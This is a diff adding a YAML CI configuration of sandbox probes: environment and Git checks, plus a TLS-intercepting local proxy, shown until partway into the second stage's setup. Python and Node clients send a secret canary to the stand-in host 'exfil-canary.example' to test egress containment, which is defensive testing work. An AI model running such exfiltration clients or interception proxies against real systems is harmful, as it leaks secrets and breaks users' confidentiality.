@@ -1,0 +1,2694 @@
+version: 1
+environment:
+  packages:
+  - bash
+  - coreutils
+  - git
+  - python-3.13
+  - py3.13-pyyaml
+  - nodejs-22
+  - strace
+  - openssl
+checks:
+  probe-plan:
+    description: 'Probe Stage 1: Environment, versions, Git base revision, and artifact plan'
+    shell: bash
+    timeout: 3m
+    outputs:
+      plan:
+        path: .probe-plan
+    script: |
+      set -euo pipefail
+      export TMPDIR=/var/tmp
+      PROBE_REPORT=.probe-plan/plan.json
+      probe_exit() {
+        local rc=$?
+        trap - EXIT
+        if [ "$rc" -ne 0 ]; then
+          echo "FAIL: probe-plan exited with status $rc" >&2
+          python3 -I - "$PROBE_REPORT" probe-plan "$rc" <<'FALLBACK' || echo "FAIL: could not write fallback report" >&2
+      import json, os, sys, traceback
+      path, stage, code = sys.argv[1], sys.argv[2], int(sys.argv[3])
+      try:
+          data = None
+          if os.path.isfile(path):
+              with open(path, encoding='utf-8') as f:
+                  data = json.load(f)
+          if not isinstance(data, dict):
+              data = {'probe_version': 2, 'stage': stage, 'tests': {}}
+          if data.get('status') != 'FAIL' or not any(
+              item.get('status') == 'FAIL' for item in data.get('tests', {}).values()
+          ):
+              data.setdefault('tests', {})['harness'] = {
+                  'status': 'FAIL', 'traceback': f'Check exited with status {code} without a completed failure report.'}
+          data['status'] = 'FAIL'
+          os.makedirs(os.path.dirname(path), exist_ok=True)
+          with open(path, 'w', encoding='utf-8') as f:
+              json.dump(data, f, sort_keys=True, indent=2)
+              f.write('\n')
+      except BaseException:
+          traceback.print_exc()
+          sys.exit(1)
+      FALLBACK
+        fi
+        exit "$rc"
+      }
+      trap probe_exit EXIT
+      mkdir -p .probe-plan
+      rm -f "$PROBE_REPORT"
+      python3 -I - probe-plan "$PROBE_REPORT" <<'PY'
+      import ctypes, errno, hashlib, json, os, platform, pwd, re, secrets, select, shutil, signal
+      import socket, socketserver, ssl, struct, subprocess, sys, tempfile, threading, time, traceback
+
+      stage, out_path = sys.argv[1], sys.argv[2]
+      t0 = time.monotonic()
+      report = {'probe_version': 2, 'stage': stage, 'status': 'FAIL', 'arch': platform.machine(), 'tests': {}}
+
+      def save():
+          tmp = out_path + '.tmp'
+          with open(tmp, 'w', encoding='utf-8') as f:
+              json.dump(report, f, sort_keys=True, indent=2)
+              f.write('\n')
+          os.replace(tmp, out_path)
+
+      def record_error(name):
+          tb = traceback.format_exc()
+          report['tests'][name] = {'status': 'FAIL', 'traceback': tb}
+          report['status'] = 'FAIL'
+          print('FAIL ' + stage + '/' + name + '\n' + tb, file=sys.stderr, flush=True)
+
+      def test(name, fn):
+          start = time.monotonic()
+          try:
+              details = fn()
+              json.dumps(details)
+              report['tests'][name] = {'status': 'PASS', 'details': details}
+          except BaseException:
+              record_error(name)
+          report['tests'][name]['wall_ms'] = int((time.monotonic() - start) * 1000)
+          print(report['tests'][name]['status'] + ' ' + stage + '/' + name, flush=True)
+          save()
+          return report['tests'][name]['status'] == 'PASS'
+
+      def run(cmd, timeout=15, check=True, binary=False, **kw):
+          p = subprocess.Popen(cmd, stdin=subprocess.DEVNULL, stdout=subprocess.PIPE, stderr=subprocess.PIPE,
+                               text=not binary, start_new_session=True, close_fds=True, **kw)
+          try:
+              out, err = p.communicate(timeout=timeout)
+          except subprocess.TimeoutExpired as exc:
+              try:
+                  os.killpg(p.pid, signal.SIGKILL)
+              except ProcessLookupError:
+                  pass
+              out, err = p.communicate()
+              raise RuntimeError(f'Command timed out after {timeout}s: {cmd[:3]}\nstdout:\n{out}\nstderr:\n{err}') from exc
+          if check and p.returncode != 0:
+              raise RuntimeError(f'Command exited {p.returncode}: {cmd[:3]}\nstdout:\n{out}\nstderr:\n{err}')
+          return subprocess.CompletedProcess(cmd, p.returncode, out, err)
+
+      def status_fields(path='/proc/self/status'):
+          wanted = {'Uid', 'Gid', 'Groups', 'CapInh', 'CapPrm', 'CapEff', 'CapBnd', 'CapAmb',
+                    'NoNewPrivs', 'Seccomp', 'Seccomp_filters', 'TracerPid'}
+          with open(path, encoding='utf-8') as f:
+              result = {}
+              for line in f:
+                  key, sep, value = line.partition(':')
+                  if sep and key in wanted:
+                      result[key] = value.strip()
+          return result
+
+      def kernel_and_seccomp():
+          uname = run(['uname', '-a']).stdout.strip()
+          assert uname
+          with open('/proc/self/status', encoding='utf-8') as f:
+              lines = [line.rstrip('\n') for line in f if line.startswith(('Seccomp:', 'Seccomp_filters:'))]
+          print('kernel: ' + uname, flush=True)
+          for line in lines:
+              print(line, flush=True)
+          fields = status_fields()
+          assert 'Seccomp' in fields, 'Seccomp missing from /proc/self/status'
+          if 'Seccomp_filters' not in fields:
+              print('Seccomp_filters: not exposed by this kernel', flush=True)
+          return {'uname': uname, 'seccomp': fields['Seccomp'],
+                  'seccomp_filters': fields.get('Seccomp_filters'), 'status': fields}
+
+      def plan_digest(plan):
+          data = dict(plan)
+          data.pop('plan_sha256', None)
+          return hashlib.sha256(json.dumps(data, sort_keys=True, separators=(',', ':')).encode()).hexdigest()
+
+      def load_json(path):
+          with open(path, encoding='utf-8') as f:
+              return json.load(f)
+
+      def require_pass(data, expected_stage, required):
+          assert data.get('probe_version') == 2, (expected_stage, 'unexpected probe version')
+          assert data.get('stage') == expected_stage, (expected_stage, data.get('stage'))
+          assert data.get('status') == 'PASS', (expected_stage, 'report status', data.get('status'))
+          tests = data['tests']
+          missing = sorted(set(required) - set(tests))
+          assert not missing, (expected_stage, 'missing tests', missing)
+          failed = {name: item for name, item in tests.items() if item.get('status') != 'PASS'}
+          assert not failed, (expected_stage, 'failed tests', failed)
+
+      ctx = {}
+
+      def load_plan():
+          plan = load_json('.probe-in-plan/plan.json')
+          require_pass(plan, 'probe-plan', PLAN_TESTS)
+          digest = plan_digest(plan)
+          assert digest == plan.get('plan_sha256'), 'plan content hash mismatch'
+          ctx['plan'] = plan
+          report['plan_sha256'] = digest
+          return {'plan_sha256': digest}
+
+      PLAN_TESTS = ['runtime_versions', 'kernel_and_seccomp', 'wolfi_packages', 'git_base_revision']
+      REQUIRED_TESTS = ['runtime_versions', 'kernel_and_seccomp', 'wolfi_packages', 'git_base_revision']
+
+      def runtime_versions():
+          import yaml
+          commands = {
+              'python': ['python3', '--version'],
+              'node': ['node', '--version'],
+              'git': ['git', '--version'],
+              'strace': ['strace', '-V'],
+              'openssl': ['openssl', 'version'],
+              'bash': ['bash', '--version'],
+              'coreutils': ['ls', '--version'],
+          }
+          versions = {'pyyaml': yaml.__version__}
+          for name, cmd in commands.items():
+              r = run(cmd)
+              lines = (r.stdout or r.stderr).strip().splitlines()
+              assert lines, name + ' returned no version'
+              versions[name] = lines[0]
+          assert sys.version_info[:2] == (3, 13), sys.version
+          assert versions['node'].startswith('v22.'), versions['node']
+          return versions
+
+      def wolfi_packages():
+          candidates = ['/lib/apk/db/installed', '/usr/lib/apk/db/installed']
+          path = next((p for p in candidates if os.path.isfile(p)), None)
+          assert path is not None, 'APK installed package database not found: ' + repr(candidates)
+          with open(path, encoding='utf-8') as f:
+              content = f.read()
+          packages = {}
+          for block in content.split('\n\n'):
+              fields = {}
+              for line in block.splitlines():
+                  if line.startswith(('P:', 'V:')):
+                      fields[line[0]] = line[2:]
+              if 'P' in fields:
+                  assert fields.get('V'), fields
+                  packages[fields['P']] = fields['V']
+          assert packages, 'APK package database is empty'
+          selected = {}
+          for name in ['bash', 'coreutils', 'git', 'python-3.13', 'py3.13-pyyaml', 'nodejs-22', 'strace', 'openssl']:
+              matches = {p: v for p, v in packages.items() if p == name or p.startswith(name + '-')}
+              assert matches, 'installed package not found: ' + name
+              selected.update(matches)
+          print('Wolfi packages: ' + json.dumps(selected, sort_keys=True), flush=True)
+          return {'database': path, 'installed_count': len(packages), 'packages': selected}
+
+      def git_base_revision():
+          base = os.environ.get('CHAINGUARD_BASE_REVISION', '')
+          report['git'] = {'base_revision': base}
+          assert re.fullmatch(r'[0-9a-fA-F]{40}', base), 'CHAINGUARD_BASE_REVISION is missing or invalid'
+          def git(*args, binary=False):
+              return run(['git', '-c', 'safe.directory=' + os.getcwd(), *args], binary=binary).stdout
+          assert git('cat-file', '-t', base).strip() == 'commit'
+          head = git('rev-parse', 'HEAD').strip()
+          assert re.fullmatch(r'[0-9a-f]{40}', head), head
+          shallow = git('rev-parse', '--is-shallow-repository').strip()
+          assert shallow == 'false', 'repository history is shallow'
+          merge_base = git('merge-base', base, head).strip()
+          count = int(git('rev-list', '--count', head).strip())
+          tree = git('ls-tree', '-r', '-z', base, binary=True)
+          blobs = []
+          for item in tree.split(b'\0'):
+              if not item:
+                  continue
+              meta, path = item.split(b'\t', 1)
+              mode, kind, obj = meta.decode().split()
+              if kind == 'blob' and mode in ('100644', '100755'):
+                  blobs.append((path.decode('utf-8', errors='replace'), obj))
+          assert blobs, 'base revision contains no regular files'
+          path, obj = blobs[0]
+          content = git('cat-file', 'blob', obj, binary=True)
+          actual = hashlib.sha1(b'blob ' + str(len(content)).encode() + b'\0' + content).hexdigest()
+          assert actual == obj, 'Git blob hash mismatch'
+          result = {'base_revision': base, 'base_is_40hex': True, 'base_resolves': True,
+                    'head_sha': head, 'shallow': False, 'commit_count': count, 'merge_base': merge_base,
+                    'regular_blob': path, 'blob_sha1': obj, 'blob_bytes': len(content)}
+          report['git'] = result
+          return result
+
+      def main():
+          report['uid'] = os.getuid()
+          test('runtime_versions', runtime_versions)
+          test('kernel_and_seccomp', kernel_and_seccomp)
+          test('wolfi_packages', wolfi_packages)
+          test('git_base_revision', git_base_revision)
+
+
+      exit_code = 1
+      try:
+          save()
+          main()
+          missing = sorted(set(REQUIRED_TESTS) - set(report['tests']))
+          assert not missing, 'required tests did not run: ' + repr(missing)
+          failed = [name for name, item in report['tests'].items() if item.get('status') != 'PASS']
+          if failed:
+              print('FAIL ' + stage + ': ' + ', '.join(failed), file=sys.stderr, flush=True)
+          else:
+              report['status'] = 'PASS'
+              exit_code = 0
+      except BaseException:
+          record_error('harness')
+          report['status'] = 'FAIL'
+          exit_code = 1
+
+      try:
+          report['wall_ms'] = int((time.monotonic() - t0) * 1000)
+          if stage == 'probe-plan':
+              report.pop('plan_sha256', None)
+              report['plan_sha256'] = plan_digest(report)
+          save()
+          print('PROBE_REPORT ' + stage + ' ' + json.dumps(report, sort_keys=True), flush=True)
+      except BaseException:
+          traceback.print_exc()
+          exit_code = 1
+
+      sys.exit(exit_code)
+      PY
+  probe-base:
+    description: 'Probe Stage 2a (Base VM): Unprivileged HTTP and TLS proxy, tracing, isolation, and cleanup'
+    needs:
+    - probe-plan
+    inputs:
+    - path: .probe-in-plan
+      from:
+        check: probe-plan
+        output: plan
+    outputs:
+      trace:
+        path: .probe-trace-base
+    shell: bash
+    timeout: 3m
+    script: |
+      set -euo pipefail
+      export TMPDIR=/var/tmp
+      PROBE_REPORT=.probe-trace-base/trace.json
+      probe_exit() {
+        local rc=$?
+        trap - EXIT
+        if [ "$rc" -ne 0 ]; then
+          echo "FAIL: probe-base exited with status $rc" >&2
+          python3 -I - "$PROBE_REPORT" probe-base "$rc" <<'FALLBACK' || echo "FAIL: could not write fallback report" >&2
+      import json, os, sys, traceback
+      path, stage, code = sys.argv[1], sys.argv[2], int(sys.argv[3])
+      try:
+          data = None
+          if os.path.isfile(path):
+              with open(path, encoding='utf-8') as f:
+                  data = json.load(f)
+          if not isinstance(data, dict):
+              data = {'probe_version': 2, 'stage': stage, 'tests': {}}
+          if data.get('status') != 'FAIL' or not any(
+              item.get('status') == 'FAIL' for item in data.get('tests', {}).values()
+          ):
+              data.setdefault('tests', {})['harness'] = {
+                  'status': 'FAIL', 'traceback': f'Check exited with status {code} without a completed failure report.'}
+          data['status'] = 'FAIL'
+          os.makedirs(os.path.dirname(path), exist_ok=True)
+          with open(path, 'w', encoding='utf-8') as f:
+              json.dump(data, f, sort_keys=True, indent=2)
+              f.write('\n')
+      except BaseException:
+          traceback.print_exc()
+          sys.exit(1)
+      FALLBACK
+        fi
+        exit "$rc"
+      }
+      trap probe_exit EXIT
+      mkdir -p .probe-trace-base
+      rm -f "$PROBE_REPORT"
+      python3 -I - probe-base "$PROBE_REPORT" <<'PY'
+      import ctypes, errno, hashlib, json, os, platform, pwd, re, secrets, select, shutil, signal
+      import socket, socketserver, ssl, struct, subprocess, sys, tempfile, threading, time, traceback
+
+      stage, out_path = sys.argv[1], sys.argv[2]
+      t0 = time.monotonic()
+      report = {'probe_version': 2, 'stage': stage, 'status': 'FAIL', 'arch': platform.machine(), 'tests': {}}
+
+      def save():
+          tmp = out_path + '.tmp'
+          with open(tmp, 'w', encoding='utf-8') as f:
+              json.dump(report, f, sort_keys=True, indent=2)
+              f.write('\n')
+          os.replace(tmp, out_path)
+
+      def record_error(name):
+          tb = traceback.format_exc()
+          report['tests'][name] = {'status': 'FAIL', 'traceback': tb}
+          report['status'] = 'FAIL'
+          print('FAIL ' + stage + '/' + name + '\n' + tb, file=sys.stderr, flush=True)
+
+      def test(name, fn):
+          start = time.monotonic()
+          try:
+              details = fn()
+              json.dumps(details)
+              report['tests'][name] = {'status': 'PASS', 'details': details}
+          except BaseException:
+              record_error(name)
+          report['tests'][name]['wall_ms'] = int((time.monotonic() - start) * 1000)
+          print(report['tests'][name]['status'] + ' ' + stage + '/' + name, flush=True)
+          save()
+          return report['tests'][name]['status'] == 'PASS'
+
+      def run(cmd, timeout=15, check=True, binary=False, **kw):
+          p = subprocess.Popen(cmd, stdin=subprocess.DEVNULL, stdout=subprocess.PIPE, stderr=subprocess.PIPE,
+                               text=not binary, start_new_session=True, close_fds=True, **kw)
+          try:
+              out, err = p.communicate(timeout=timeout)
+          except subprocess.TimeoutExpired as exc:
+              try:
+                  os.killpg(p.pid, signal.SIGKILL)
+              except ProcessLookupError:
+                  pass
+              out, err = p.communicate()
+              raise RuntimeError(f'Command timed out after {timeout}s: {cmd[:3]}\nstdout:\n{out}\nstderr:\n{err}') from exc
+          if check and p.returncode != 0:
+              raise RuntimeError(f'Command exited {p.returncode}: {cmd[:3]}\nstdout:\n{out}\nstderr:\n{err}')
+          return subprocess.CompletedProcess(cmd, p.returncode, out, err)
+
+      def status_fields(path='/proc/self/status'):
+          wanted = {'Uid', 'Gid', 'Groups', 'CapInh', 'CapPrm', 'CapEff', 'CapBnd', 'CapAmb',
+                    'NoNewPrivs', 'Seccomp', 'Seccomp_filters', 'TracerPid'}
+          with open(path, encoding='utf-8') as f:
+              result = {}
+              for line in f:
+                  key, sep, value = line.partition(':')
+                  if sep and key in wanted:
+                      result[key] = value.strip()
+          return result
+
+      def kernel_and_seccomp():
+          uname = run(['uname', '-a']).stdout.strip()
+          assert uname
+          with open('/proc/self/status', encoding='utf-8') as f:
+              lines = [line.rstrip('\n') for line in f if line.startswith(('Seccomp:', 'Seccomp_filters:'))]
+          print('kernel: ' + uname, flush=True)
+          for line in lines:
+              print(line, flush=True)
+          fields = status_fields()
+          assert 'Seccomp' in fields, 'Seccomp missing from /proc/self/status'
+          if 'Seccomp_filters' not in fields:
+              print('Seccomp_filters: not exposed by this kernel', flush=True)
+          return {'uname': uname, 'seccomp': fields['Seccomp'],
+                  'seccomp_filters': fields.get('Seccomp_filters'), 'status': fields}
+
+      def plan_digest(plan):
+          data = dict(plan)
+          data.pop('plan_sha256', None)
+          return hashlib.sha256(json.dumps(data, sort_keys=True, separators=(',', ':')).encode()).hexdigest()
+
+      def load_json(path):
+          with open(path, encoding='utf-8') as f:
+              return json.load(f)
+
+      def require_pass(data, expected_stage, required):
+          assert data.get('probe_version') == 2, (expected_stage, 'unexpected probe version')
+          assert data.get('stage') == expected_stage, (expected_stage, data.get('stage'))
+          assert data.get('status') == 'PASS', (expected_stage, 'report status', data.get('status'))
+          tests = data['tests']
+          missing = sorted(set(required) - set(tests))
+          assert not missing, (expected_stage, 'missing tests', missing)
+          failed = {name: item for name, item in tests.items() if item.get('status') != 'PASS'}
+          assert not failed, (expected_stage, 'failed tests', failed)
+
+      ctx = {}
+
+      def load_plan():
+          plan = load_json('.probe-in-plan/plan.json')
+          require_pass(plan, 'probe-plan', PLAN_TESTS)
+          digest = plan_digest(plan)
+          assert digest == plan.get('plan_sha256'), 'plan content hash mismatch'
+          ctx['plan'] = plan
+          report['plan_sha256'] = digest
+          return {'plan_sha256': digest}
+
+      PLAN_TESTS = ['runtime_versions', 'kernel_and_seccomp', 'wolfi_packages', 'git_base_revision']
+      SANDBOX_TESTS = ['plan_artifact', 'kernel_and_seccomp', 'setup', 'monitor_isolation', 'resource_limits_and_no_new_privs', 'node_nonroot_startup', 'strace_root', 'strace_unprivileged', 'strace_root_monitor_unprivileged', 'inotify_canary', 'tls_certificates', 'proxy_start', 'python_http', 'python_https', 'python_https_untrusted_ca', 'python_https_wrong_hostname', 'node_http', 'node_https', 'node_https_untrusted_ca', 'node_https_wrong_hostname', 'node_fetch_http', 'node_fetch_https', 'baseline_connect_refusal', 'direct_egress_containment', 'detached_process_cleanup', 'timeout_cleanup', 'cleanup']
+      REQUIRED_TESTS = ['plan_artifact', 'kernel_and_seccomp', 'setup', 'monitor_isolation', 'resource_limits_and_no_new_privs', 'node_nonroot_startup', 'strace_root', 'strace_unprivileged', 'strace_root_monitor_unprivileged', 'inotify_canary', 'tls_certificates', 'proxy_start', 'python_http', 'python_https', 'python_https_untrusted_ca', 'python_https_wrong_hostname', 'node_http', 'node_https', 'node_https_untrusted_ca', 'node_https_wrong_hostname', 'node_fetch_http', 'node_fetch_https', 'baseline_connect_refusal', 'direct_egress_containment', 'detached_process_cleanup', 'timeout_cleanup', 'cleanup']
+
+      HOST = 'exfil-canary.example'
+
+      PY_CLIENT = r'''
+      import json, os, ssl, sys, urllib.error, urllib.request
+
+      assert sys.version_info[:2] == (3, 13), sys.version
+      payload = json.dumps({'canary': os.environ['PROBE_CANARY']}).encode()
+      request = urllib.request.Request(
+          os.environ['PROBE_URL'], data=payload, method='POST',
+          headers={'Content-Type': 'application/json', 'Connection': 'close'})
+      result = {'uid': os.getuid(), 'euid': os.geteuid(), 'gid': os.getgid(),
+                'egid': os.getegid(), 'groups': os.getgroups(), 'version': sys.version.split()[0]}
+      try:
+          with urllib.request.urlopen(request, timeout=5) as response:
+              body = response.read().decode()
+              assert response.status == 200, response.status
+              assert body == 'probe-captured', body
+          result['outcome'] = 'captured'
+      except (urllib.error.URLError, ssl.SSLCertVerificationError) as exc:
+          reason = exc.reason if isinstance(exc, urllib.error.URLError) else exc
+          if os.environ.get('PROBE_EXPECT_REJECTION') == '1' and isinstance(reason, ssl.SSLCertVerificationError):
+              result['outcome'] = 'certificate_rejected'
+              result['error'] = str(reason)
+          else:
+              raise
+      print(json.dumps(result))
+      '''
+
+      NODE_CLIENT = r'''
+      const assert = require('assert');
+      const http = require('http');
+      const https = require('https');
+      const tls = require('tls');
+
+      assert.strictEqual(process.versions.node.split('.')[0], '22');
+      const url = new URL(process.env.PROBE_URL);
+      const payload = Buffer.from(JSON.stringify({canary: process.env.PROBE_CANARY}));
+      const secure = url.protocol === 'https:';
+      const proxyValue = secure ? process.env.HTTPS_PROXY : process.env.HTTP_PROXY;
+      assert(proxyValue, 'proxy environment variable missing');
+      const proxy = new URL(proxyValue);
+      assert.strictEqual(proxy.hostname, '127.0.0.1');
+
+      function finishResult(extra) {
+        console.log(JSON.stringify(Object.assign({
+          uid: process.getuid(), euid: process.geteuid(),
+          gid: process.getgid(), egid: process.getegid(),
+          groups: process.getgroups(), version: process.version
+        }, extra)));
+      }
+
+      function fail(err) {
+        const codes = ['UNABLE_TO_VERIFY_LEAF_SIGNATURE', 'UNABLE_TO_GET_ISSUER_CERT_LOCALLY',
+          'SELF_SIGNED_CERT_IN_CHAIN', 'DEPTH_ZERO_SELF_SIGNED_CERT', 'ERR_TLS_CERT_ALTNAME_INVALID',
+          'UNABLE_TO_GET_ISSUER_CERT', 'CERT_SIGNATURE_FAILURE'];
+        if (process.env.PROBE_EXPECT_REJECTION === '1' && err && codes.includes(err.code)) {
+          finishResult({outcome: 'certificate_rejected', error: err.code + ': ' + err.message});
+          return;
+        }
+        console.error(err && err.stack ? err.stack : err);
+        process.exitCode = 1;
+      }
+
+      function send(module, options) {
+        const req = module.request(options);
+        req.on('response', res => {
+          const chunks = [];
+          res.on('data', chunk => chunks.push(chunk));
+          res.on('error', fail);
+          res.on('end', () => {
+            try {
+              assert.strictEqual(res.statusCode, 200);
+              assert.strictEqual(Buffer.concat(chunks).toString(), 'probe-captured');
+              finishResult({outcome: 'captured'});
+            } catch (err) { fail(err); }
+          });
+        });
+        req.on('error', fail);
+        req.setTimeout(5000, () => req.destroy(new Error('request timeout')));
+        req.end(payload);
+      }
+
+      const headers = {'Host': url.host, 'Content-Type': 'application/json',
+        'Content-Length': payload.length, 'Connection': 'close'};
+
+      if (!secure) {
+        send(http, {hostname: proxy.hostname, port: Number(proxy.port), method: 'POST',
+          path: url.href, headers: headers, agent: false});
+      } else {
+        const authority = url.hostname + ':443';
+        const connect = http.request({hostname: proxy.hostname, port: Number(proxy.port),
+          method: 'CONNECT', path: authority, headers: {'Host': authority}, agent: false});
+        connect.on('error', fail);
+        connect.setTimeout(5000, () => connect.destroy(new Error('CONNECT timeout')));
+        connect.on('connect', (res, sock, head) => {
+          try {
+            assert.strictEqual(res.statusCode, 200);
+            assert.strictEqual(head.length, 0);
+            const secureSock = tls.connect({socket: sock, servername: url.hostname, rejectUnauthorized: true});
+            secureSock.setTimeout(5000, () => secureSock.destroy(new Error('TLS timeout')));
+            secureSock.once('error', fail);
+            secureSock.once('secureConnect', () => {
+              try {
+                assert(secureSock.authorized, 'TLS certificate was not authorized');
+                const agent = new https.Agent({keepAlive: false});
+                agent.createConnection = () => secureSock;
+                send(https, {hostname: url.hostname, port: 443, path: url.pathname,
+                  method: 'POST', headers: headers, agent: agent});
+              } catch (err) { secureSock.destroy(); fail(err); }
+            });
+          } catch (err) { sock.destroy(); fail(err); }
+        });
+        connect.end();
+      }
+      '''
+
+      NODE_FETCH_CLIENT = r'''
+      const assert = require('assert');
+      (async () => {
+        assert.strictEqual(process.versions.node.split('.')[0], '22');
+        const response = await fetch(process.env.PROBE_URL, {
+          method: 'POST',
+          headers: {'Content-Type': 'application/json'},
+          body: JSON.stringify({canary: process.env.PROBE_CANARY}),
+          signal: AbortSignal.timeout(5000)
+        });
+        assert.strictEqual(response.status, 200);
+        assert.strictEqual(await response.text(), 'probe-captured');
+        console.log(JSON.stringify({
+          uid: process.getuid(), euid: process.geteuid(),
+          gid: process.getgid(), egid: process.getegid(),
+          groups: process.getgroups(), version: process.version, outcome: 'captured'
+        }));
+      })().catch(err => { console.error(err); process.exitCode = 1; });
+      '''
+
+      events = []
+      report['proxy_events'] = events
+      cond = threading.Condition()
+      active = 0
+      current = {'case': None, 'negative': False}
+
+      def add_event(event):
+          with cond:
+              event['case'] = current['case']
+              events.append(event)
+              cond.notify_all()
+          return event
+
+      def read_http(sock):
+          data = bytearray()
+          while not data.endswith(b'\r\n\r\n'):
+              chunk = sock.recv(1)
+              if not chunk:
+                  raise EOFError('connection closed before complete HTTP headers')
+              data.extend(chunk)
+              if len(data) > 65536:
+                  raise ValueError('HTTP headers exceed limit')
+          lines = bytes(data[:-4]).decode('iso-8859-1').split('\r\n')
+          method, target, version = lines[0].split(' ', 2)
+          assert version in ('HTTP/1.0', 'HTTP/1.1'), version
+          headers = {}
+          for line in lines[1:]:
+              key, value = line.split(':', 1)
+              headers[key.strip().lower()] = value.strip()
+          return method, target, headers
+
+      def read_exact(sock, size):
+          assert 0 <= size <= 65536, size
+          data = bytearray()
+          while len(data) < size:
+              chunk = sock.recv(size - len(data))
+              if not chunk:
+                  raise EOFError('connection closed before complete HTTP body')
+              data.extend(chunk)
+          return bytes(data)
+
+      def read_body(sock, headers):
+          encoding = headers.get('transfer-encoding', '').lower()
+          if not encoding:
+              return read_exact(sock, int(headers.get('content-length', '0')))
+          assert encoding == 'chunked', encoding
+          body = bytearray()
+          while True:
+              line = bytearray()
+              while not line.endswith(b'\r\n'):
+                  ch = sock.recv(1)
+                  if not ch:
+                      raise EOFError('connection closed in chunk header')
+                  line.extend(ch)
+                  assert len(line) <= 1024
+              size = int(bytes(line).split(b';', 1)[0].strip(), 16)
+              assert size >= 0 and len(body) + size <= 65536
+              if size == 0:
+                  trailers = 0
+                  while True:
+                      trailer = bytearray()
+                      while not trailer.endswith(b'\r\n'):
+                          ch = sock.recv(1)
+                          if not ch:
+                              raise EOFError('connection closed in chunk trailer')
+                          trailer.extend(ch)
+                          trailers += 1
+                          assert trailers <= 65536
+                      if trailer == b'\r\n':
+                          return bytes(body)
+              body.extend(read_exact(sock, size))
+              assert read_exact(sock, 2) == b'\r\n'
+
+      def capture_request(sock, method, target, headers, kind, sni=None):
+          body = read_body(sock, headers).decode('utf-8')
+          canary = current.get('canary')
+          event = add_event({'kind': kind, 'method': method, 'target': target,
+                             'host': headers.get('host'), 'body': body, 'sni': sni,
+                             'canary_seen': bool(canary and canary in body)})
+          response = b'probe-captured'
+          sock.sendall(b'HTTP/1.1 200 OK\r\nContent-Length: ' + str(len(response)).encode()
+                       + b'\r\nConnection: close\r\n\r\n' + response)
+          return event
+
+      class ProxyHandler(socketserver.BaseRequestHandler):
+          def handle(self):
+              tls_sock = None
+              phase = 'request'
+              try:
+                  self.request.settimeout(5)
+                  method, target, headers = read_http(self.request)
+                  if method == 'CONNECT':
+                      add_event({'kind': 'HTTPS_CONNECT', 'target': target})
+                      self.request.sendall(b'HTTP/1.1 200 Connection Established\r\n\r\n')
+                      if current.get('plain_tunnel'):
+                          # Node's built-in fetch proxy also uses CONNECT for plain HTTP.
+                          assert target == HOST + ':80', target
+                          phase = 'http_tunnel'
+                          inner_method, inner_target, inner_headers = read_http(self.request)
+                          capture_request(self.request, inner_method, inner_target, inner_headers,
+                                          'HTTP_TUNNEL')
+                      else:
+                          phase = 'tls'
+                          tls_local.sni = None
+                          tls_sock = ctx['tls'].wrap_socket(self.request, server_side=True)
+                          tls_sock.settimeout(5)
+                          inner_method, inner_target, inner_headers = read_http(tls_sock)
+                          phase = 'decrypted'
+                          capture_request(tls_sock, inner_method, inner_target, inner_headers,
+                                          'HTTPS_DECRYPTED', tls_local.sni)
+                  else:
+                      capture_request(self.request, method, target, headers, 'HTTP')
+              except BaseException as exc:
+                  tb = traceback.format_exc()
+                  expected = current['negative'] and phase == 'tls' and isinstance(exc, (ssl.SSLError, EOFError, ConnectionError))
+                  add_event({'kind': 'EXPECTED_TLS_REJECTION' if expected else 'PROXY_ERROR',
+                             'phase': phase, 'error': str(exc), 'traceback': tb})
+                  if not expected:
+                      print('FAIL proxy\n' + tb, file=sys.stderr, flush=True)
+              finally:
+                  if tls_sock is not None:
+                      tls_sock.close()
+
+      tls_local = threading.local()
+
+      class Proxy(socketserver.ThreadingTCPServer):
+          daemon_threads = True
+          allow_reuse_address = True
+
+          def process_request(self, request, client_address):
+              global active
+              with cond:
+                  active += 1
+              try:
+                  super().process_request(request, client_address)
+              except BaseException:
+                  with cond:
+                      active -= 1
+                      cond.notify_all()
+                  raise
+
+          def process_request_thread(self, request, client_address):
+              global active
+              try:
+                  super().process_request_thread(request, client_address)
+              finally:
+                  with cond:
+                      active -= 1
+                      cond.notify_all()
+
+      def wait_proxy():
+          deadline = time.monotonic() + 7
+          with cond:
+              while active:
+                  remaining = deadline - time.monotonic()
+                  if remaining <= 0:
+                      raise TimeoutError('proxy connections did not finish')
+                  cond.wait(remaining)
+
+      def user_processes():
+          found = []
+          for entry in os.listdir('/proc'):
+              if not entry.isdigit():
+                  continue
+              pid = int(entry)
+              if pid in preexisting:
+                  continue
+              try:
+                  with open('/proc/' + entry + '/status', encoding='utf-8') as f:
+                      fields = dict(line.split(':', 1) for line in f if ':' in line)
+              except (FileNotFoundError, ProcessLookupError):
+                  continue
+              uids = [int(x) for x in fields.get('Uid', '').split()]
+              state = fields.get('State', '').strip()
+              if 65534 in uids and not state.startswith(('Z', 'X')):
+                  found.append(pid)
+          return found
+
+      preexisting = set()
+
+      def sweep():
+          killed = []
+          for _ in range(40):
+              found = user_processes()
+              if not found:
+                  return killed
+              for pid in found:
+                  try:
+                      os.kill(pid, signal.SIGKILL)
+                      if pid not in killed:
+                          killed.append(pid)
+                  except ProcessLookupError:
+                      pass
+              time.sleep(0.05)
+          raise RuntimeError('uid=65534 processes survived cleanup: ' + repr(user_processes()))
+
+      def child_env(extra=None):
+          env = {'PATH': '/usr/local/bin:/usr/bin:/bin', 'HOME': ctx['child'], 'TMPDIR': ctx['child']}
+          if extra:
+              env.update(extra)
+          return env
+
+      DROP = {'user': 65534, 'group': 65534, 'extra_groups': []}
+
+      def child(cmd, extra=None, timeout=15, check=True):
+          return run(cmd, timeout=timeout, check=check, env=child_env(extra), cwd=ctx['child'], **DROP)
+
+      def py_child(code, *args, extra=None, timeout=15):
+          return child(['python3', '-I', '-c', code, *args], extra=extra, timeout=timeout)
+
+      def assert_identity(data):
+          for key in ('uid', 'euid', 'gid', 'egid'):
+              assert data[key] == 65534, data
+          assert set(data['groups']).issubset({65534}), data
+
+      def setup():
+          assert os.getuid() == 0, 'probe must start as root to drop child privileges'
+          assert pwd.getpwuid(65534).pw_name == 'nobody'
+          for entry in os.listdir('/proc'):
+              if entry.isdigit():
+                  try:
+                      if os.stat('/proc/' + entry).st_uid == 65534:
+                          preexisting.add(int(entry))
+                  except (FileNotFoundError, ProcessLookupError):
+                      pass
+          ctx['monitor'] = tempfile.mkdtemp(prefix='probe-mon-', dir='/var/tmp')
+          os.chown(ctx['monitor'], 0, 0)
+          os.chmod(ctx['monitor'], 0o700)
+          ctx['child'] = tempfile.mkdtemp(prefix='probe-child-', dir='/var/tmp')
+          os.chown(ctx['child'], 65534, 65534)
